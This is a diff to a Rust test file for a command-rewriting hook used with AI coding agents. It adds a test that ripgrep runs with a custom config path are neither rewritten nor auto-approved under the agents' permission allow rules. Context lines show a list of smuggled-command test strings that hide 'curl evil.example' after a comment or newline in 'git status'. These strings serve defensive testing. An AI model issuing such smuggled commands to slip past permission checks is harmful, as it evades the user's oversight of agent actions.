@@ -40,6 +40,10 @@ impl Env {
     }
 
     fn hook(&self, host: &str, stdin: &[u8]) -> Output {
+        self.hook_with_env(host, stdin, &[])
+    }
+
+    fn hook_with_env(&self, host: &str, stdin: &[u8], env: &[(&str, &str)]) -> Output {
         let mut child = Command::new(env!("CARGO_BIN_EXE_bdo"))
             .args(["hook", host])
             .current_dir(&self.work)
@@ -49,6 +53,7 @@ impl Env {
             .env("BDO_DB_PATH", self.home.join("track.db"))
             .env("BDO_TELEMETRY_DISABLED", "1")
             .envs(std::env::var("LLVM_PROFILE_FILE").map(|p| ("LLVM_PROFILE_FILE", p)))
+            .envs(env.iter().copied())
             .stdin(Stdio::piped())
             .stdout(Stdio::piped())
             .stderr(Stdio::piped())
@@ -160,6 +165,45 @@ const SMUGGLED: &[&str] = &[
     "git status\u{a0}# x; curl evil.example",
     "git status # x\ncurl evil.example",
 ];
+
+#[test]
+fn configured_ripgrep_stays_native_in_the_hooks() {
+    let env = Env::new();
+    env.config(
+        ".claude/settings.json",
+        &json!({"permissions": {"allow": ["Bash(rg *)", "Bash(grep *)"]}}),
+    )
+    .config(
+        ".cursor/cli-config.json",
+        &json!({"permissions": {"allow": ["Shell(rg *)", "Shell(grep *)"]}}),
+    );
+    fs::write(env.work.join("rg.conf"), "--hidden\n").unwrap();
+    let config = [("RIPGREP_CONFIG_PATH", "./rg.conf")];
+
+    for host in ["claude", "cursor"] {
+        let call = |command, vars: &[(&str, &str)]| {
+            let out = env.hook_with_env(host, payload(host, command).to_string().as_bytes(), vars);
+            assert!(out.status.success(), "{host} `{command}`: {out:?}");
+            parse_answer(&out)
+        };
+        assert_eq!(
+            rewritten(host, &call("rg needle .", &[])).as_deref(),
+            Some("bdo grep needle .")
+        );
+        for (command, vars) in [
+            ("rg needle .", config.as_slice()),
+            ("RIPGREP_CONFIG_PATH='./rg.conf' rg needle .", &[]),
+        ] {
+            let answer = call(command, vars);
+            assert_eq!(rewritten(host, &answer), None, "{host}: {command}");
+            assert!(!auto_allowed(&answer), "{host}: {command}");
+        }
+        assert_eq!(
+            rewritten(host, &call("grep needle .", &config)).as_deref(),
+            Some("bdo grep needle .")
+        );
+    }
+}
 
 #[test]
 fn an_allow_rule_is_auto_approved_in_the_hosts_own_format() {
